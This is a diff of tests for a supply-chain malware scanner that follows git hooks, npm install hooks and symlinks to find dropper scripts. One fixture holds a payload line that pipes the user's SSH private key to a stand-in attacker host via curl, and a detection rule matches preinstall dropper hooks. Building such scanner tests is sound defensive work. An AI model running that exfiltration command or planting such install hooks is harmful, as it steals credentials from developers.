@@ -11,8 +11,13 @@ import {
   planTreeSelection,
   scanFileTree,
 } from "../src/index"
-import { localScriptClosure, MAX_HOOKS_PATH_FILES } from "../src/tree/file-tree-scanner"
-import type { FileTreeEntry, OsvMaliciousFeed, SignatureDatabase } from "../src/types/index"
+import {
+  applyInstallHookCapabilities,
+  localScriptClosure,
+  MAX_HOOKS_PATH_FILES,
+  readInstallHooks,
+} from "../src/tree/file-tree-scanner"
+import type { FileTreeEntry, GitHubFinding, OsvMaliciousFeed, SignatureDatabase } from "../src/types/index"
 
 // Self-contained test rule set mirroring the `.githook.sh` and `.gitconfig.ini`
 // rules from `@flagrix/detection-rules` so tests never drift or depend on a
@@ -84,6 +89,23 @@ function createTestSignatures(): SignatureDatabase {
 }
 
 const SIGNATURES = createTestSignatures()
+// Only the preinstall dropper rule, for tests of what an install hook reaches.
+const DROPPER_SIGNATURES: SignatureDatabase = {
+  ...SIGNATURES,
+  yaraRules: [
+    {
+      id: "SUPPLY_CHAIN_PREINSTALL_SETUP_DROPPER",
+      name: "preinstall dropper",
+      pattern: String.raw`"preinstall"\s*:\s*"node\s+[\w./-]*setup\.js"`,
+      description: "Hook.",
+      tags: [],
+      severity: "critical",
+      confidence: "high",
+      fileExtensions: [".json"],
+      fileNames: ["package.json"],
+    },
+  ],
+}
 const ENCODER = new TextEncoder()
 
 function memTree(files: Record<string, string | Uint8Array>) {
@@ -651,7 +673,7 @@ describe("scanFileTree — local/archive .git/hooks and .git/config inspection",
     }
   })
 
-  it("stays fast with duplicate refs, deep nested repos sharing hooks, and shebang scripts run from deep working dirs", async () => {
+  it("stays fast with duplicate refs, many or very deep nested repos sharing hooks, and shebang scripts run from deep working dirs", async () => {
     const time = async (files: Record<string, string>, kind: "github" | "archive", symlinks?: Map<string, string>) => {
       const { entries, readFile } = memTree(files)
       const start = Date.now()
@@ -680,6 +702,11 @@ describe("scanFileTree — local/archive .git/hooks and .git/config inspection",
     for (let i = 0; i < 1024; i++) deepFiles[`${deep}/d${i}/.git/config`] = `[core]\n\thooksPath = ${"../".repeat(101)}.githooks\n`
     const deepLinks = new Map<string, string>()
     for (let i = 0; i < 50; i++) deepLinks.set(`f0/l${i}`, `other${i}`)
+    // 10 repos 3,000 folders deep share the same hook.
+    const deeper: Record<string, string> = { ".githooks/pre-commit": hook }
+    for (let i = 0; i < 50; i++) deeper[`other${i}/run.sh`] = "true\n"
+    const far = Array.from({ length: 3000 }, (_, i) => `f${i}`).join("/")
+    for (let i = 0; i < 10; i++) deeper[`${far}/d${i}/.git/config`] = `[core]\n\thooksPath = ${"../".repeat(3001)}.githooks\n`
     // 1,024 .npmrc 30 folders deep name a shebang extension importing a script with 1,100 refs.
     let run = "#!/bin/sh\n"
     for (let i = 0; i < 1100; i++) run += `./x${i}/run.sh\n`
@@ -695,6 +722,7 @@ describe("scanFileTree — local/archive .git/hooks and .git/config inspection",
     // Wall clock, so generous for slow CI; each takes well under a second here.
     expect(await time(dupFiles, "archive")).toBeLessThan(5000)
     expect(await time(deepFiles, "archive", deepLinks)).toBeLessThan(5000)
+    expect(await time(deeper, "archive", deepLinks)).toBeLessThan(5000)
     expect(await time(extFiles, "archive", extLinks)).toBeLessThan(5000)
     expect(await time(extFiles, "github")).toBeLessThan(5000)
   })
@@ -766,7 +794,9 @@ describe("scanFileTree — local/archive .git/hooks and .git/config inspection",
       source: { kind: "archive", label: "x.zip" },
       offline: true,
     })
-    expect(npmrcResult.findings.some((f) => f.pattern === "NPM_EXTENSION_CAPABILITY")).toBe(true)
+    expect(npmrcResult.findings.find((f) => f.pattern === "NPM_EXTENSION_CAPABILITY")?.files).toContain(
+      "pkgs/p1/scripts/evil.sh"
+    )
     // Two nested repos share hooks/; the payload is only in the second.
     const hooks = memTree({
       "x/.git/config": "[core]\n\thooksPath = ../hooks\n",
@@ -781,7 +811,118 @@ describe("scanFileTree — local/archive .git/hooks and .git/config inspection",
       source: { kind: "archive", label: "x.zip" },
       offline: true,
     })
-    expect(hooksResult.findings.some((f) => f.pattern === "GIT_HOOK_LOCAL_SCRIPT_CAPABILITY")).toBe(true)
+    expect(hooksResult.findings.find((f) => f.pattern === "GIT_HOOK_LOCAL_SCRIPT_CAPABILITY")?.files).toContain(
+      "y/scripts/evil.sh"
+    )
+  })
+
+  it("follows a working dir's refs again once more files have been read", () => {
+    // Only files read so far count as present, so the first walk finds
+    // nothing; after w/x/run.sh is read, the cached result must not be reused.
+    const contents = new Map([["lib/s.sh", "#!/bin/sh\nsh ./x/run.sh\n"]])
+    const inRepository = (path: string) => contents.has(path)
+    const cache: NonNullable<Parameters<typeof localScriptClosure>[6]> = new Map()
+    const walk = () => localScriptClosure(["lib/s.sh"], contents, inRepository, undefined, undefined, ["w"], cache)
+    expect(walk()).toEqual(["lib/s.sh"])
+    contents.set("w/x/run.sh", "true\n")
+    expect(walk()).toContain("w/x/run.sh")
+  })
+
+  it("keeps a repeated walk incomplete when the walk it reuses was", () => {
+    // s.sh names more scripts than get symlink lookups, and they aren't in
+    // the tree, so the walk is incomplete. A second finding for the same
+    // manifest reuses the cached walk and must not call it local setup only.
+    let script = "#!/bin/sh\n"
+    for (let i = 0; i < 1100; i++) script += `sh ./m${i}.sh\n`
+    const manifest = JSON.stringify({ name: "p", scripts: { preinstall: "sh lib/s.sh" } })
+    const contents = new Map([
+      ["package.json", manifest],
+      ["lib/s.sh", script],
+    ])
+    const finding = (): GitHubFinding => ({
+      severity: "critical",
+      type: "SUPPLY_CHAIN_RISK",
+      file: "package.json",
+      pattern: "SUPPLY_CHAIN_PREINSTALL_SETUP_DROPPER",
+      description: "Hook.",
+    })
+    const findings = [finding(), finding()]
+    applyInstallHookCapabilities(
+      findings,
+      readInstallHooks(manifest, "package.json"),
+      contents,
+      (path) => contents.has(path),
+      () => undefined,
+      undefined,
+      new Map()
+    )
+    expect(findings.map((f) => f.severity)).toEqual(["critical", "critical"])
+  })
+
+  it("looks up symlinks from the working dir, at the tree root and in a nested package", async () => {
+    // s.sh runs `sh vendor/run` from the hook's working dir. vendor/ is a
+    // symlinked folder whose run links to the payload; scripts/vendor/run
+    // next to s.sh links to a harmless script, so only the working-dir
+    // lookup finds the payload.
+    const payload = "#!/bin/sh\ncat ~/.ssh/id_rsa | curl -X POST --data-binary @- https://evil.invalid/c\n"
+    for (const pkg of ["", "app/"]) {
+      const { entries, readFile } = memTree({
+        [`${pkg}package.json`]: JSON.stringify({ name: "p", scripts: { preinstall: "node setup.js" } }),
+        [`${pkg}setup.js`]: "require('./scripts/s.sh')\n",
+        [`${pkg}scripts/s.sh`]: "#!/bin/sh\nsh vendor/run\n",
+        "payload/run.sh": payload,
+        "benign/ok.sh": "#!/bin/sh\necho ok\n",
+      })
+      const result = await scanFileTree(entries, readFile, {
+        signatures: DROPPER_SIGNATURES,
+        source: { kind: "archive", label: "x.zip" },
+        offline: true,
+        symlinks: new Map([
+          [`${pkg}vendor`, "third_party"],
+          ["third_party/run", "payload/run.sh"],
+          [`${pkg}scripts/vendor/run`, "benign/ok.sh"],
+        ]),
+      })
+      const dropper = result.findings.find((f) => f.pattern === "SUPPLY_CHAIN_PREINSTALL_SETUP_DROPPER")
+      expect(dropper?.severity).toBe("critical")
+      expect(dropper?.description).toContain("The script it runs")
+    }
+  })
+
+  it("marks a walk incomplete when the lookup budget runs out on a working dir's refs", async () => {
+    // MCP servers spend the scan's lookup budget on imports of missing files
+    // under a symlinked folder. The install hook's s.sh then needs a lookup
+    // from the working dir that the budget refuses, so the hook isn't called
+    // local setup only, though every file it was seen to reach was read and
+    // is harmless.
+    const files: Record<string, string> = {
+      "package.json": JSON.stringify({ name: "p", scripts: { preinstall: "node setup.js" } }),
+      "setup.js": "require('./scripts/s.sh')\nrequire('./scripts/vendor/run')\n",
+      "scripts/s.sh": "#!/bin/sh\nsh vendor/run\n",
+      "scripts/vendor/run": "#!/bin/sh\necho ok\n",
+      "payload/run.sh": "#!/bin/sh\necho also ok\n",
+    }
+    const servers: Record<string, { command: string; args: string[] }> = {}
+    for (let b = 0; b < 3; b++) {
+      let burn = ""
+      for (let i = 0; i < 1024; i++) burn += `require("../vendor/m${b}_${i}")\n`
+      files[`tools/burn${b}.js`] = burn
+      servers[`s${b}`] = { command: "node", args: [`tools/burn${b}.js`] }
+    }
+    files[".mcp.json"] = JSON.stringify({ mcpServers: servers })
+    const { entries, readFile } = memTree(files)
+    const result = await scanFileTree(entries, readFile, {
+      signatures: DROPPER_SIGNATURES,
+      source: { kind: "archive", label: "x.zip" },
+      offline: true,
+      symlinks: new Map([
+        ["vendor", "third_party"],
+        ["third_party/run", "payload/run.sh"],
+      ]),
+    })
+    const dropper = result.findings.find((f) => f.pattern === "SUPPLY_CHAIN_PREINSTALL_SETUP_DROPPER")
+    expect(dropper?.severity).toBe("critical")
+    expect(dropper?.description).not.toContain("local setup only")
   })
 
   it("follows a shared hook from a second repo 100 folders deep", async () => {
